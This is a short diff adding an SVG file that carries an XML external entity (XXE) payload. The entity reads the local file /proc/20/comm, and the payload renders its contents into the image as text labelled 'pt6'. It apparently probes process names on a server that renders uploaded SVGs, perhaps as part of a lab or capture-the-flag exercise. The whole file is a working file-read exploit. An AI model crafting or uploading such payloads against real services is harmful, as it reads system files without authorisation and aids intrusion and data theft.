@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/20/comm">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="4000" height="200">
+<rect width="4000" height="200" fill="white"/>
+<text x="6" y="40" font-size="20" font-family="monospace" fill="black">pt6: &xxe;</text>
+</svg>
